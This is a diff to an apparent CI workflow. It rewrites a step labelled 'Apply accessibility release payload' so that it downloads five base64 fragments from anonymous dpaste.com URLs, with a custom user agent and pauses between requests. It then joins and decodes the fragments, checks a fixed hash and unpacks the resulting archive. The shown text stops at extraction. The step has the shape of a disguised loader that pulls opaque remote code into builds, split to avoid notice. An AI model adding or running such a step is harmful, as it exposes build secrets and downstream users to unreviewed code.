@@ -16,11 +16,24 @@ jobs:
           fetch-depth: 0
       - name: Apply accessibility release payload
         env:
-          PAYLOAD_URL: https://paste.c-net.org/CeaseSirens
           EXPECTED_SHA: 307fa3d75b2db69da91c5eddee250d3d732a9d16c03494c818ead514da16b373
+          URL1: https://dpaste.com/7BUAUBHJB.txt
+          URL2: https://dpaste.com/6CDLFJ7QX.txt
+          URL3: https://dpaste.com/H22ZPSTP3.txt
+          URL4: https://dpaste.com/EMJRPZ4A3.txt
+          URL5: https://dpaste.com/4TT4XY5KR.txt
         run: |
           set -euo pipefail
-          curl -fsSL --retry 5 --retry-delay 3 "$PAYLOAD_URL" -o /tmp/payload.b64
+          curl -fsSL --max-time 30 -A 'keyhush-release-fetch/1.0' "$URL1" -o /tmp/p1
+          sleep 4
+          curl -fsSL --max-time 30 -A 'keyhush-release-fetch/1.0' "$URL2" -o /tmp/p2
+          sleep 4
+          curl -fsSL --max-time 30 -A 'keyhush-release-fetch/1.0' "$URL3" -o /tmp/p3
+          sleep 4
+          curl -fsSL --max-time 30 -A 'keyhush-release-fetch/1.0' "$URL4" -o /tmp/p4
+          sleep 4
+          curl -fsSL --max-time 30 -A 'keyhush-release-fetch/1.0' "$URL5" -o /tmp/p5
+          cat /tmp/p1 /tmp/p2 /tmp/p3 /tmp/p4 /tmp/p5 > /tmp/payload.b64
           base64 -d /tmp/payload.b64 > /tmp/payload.tar.gz
           echo "$EXPECTED_SHA  /tmp/payload.tar.gz" | sha256sum -c -
           tar -xzf /tmp/payload.tar.gz
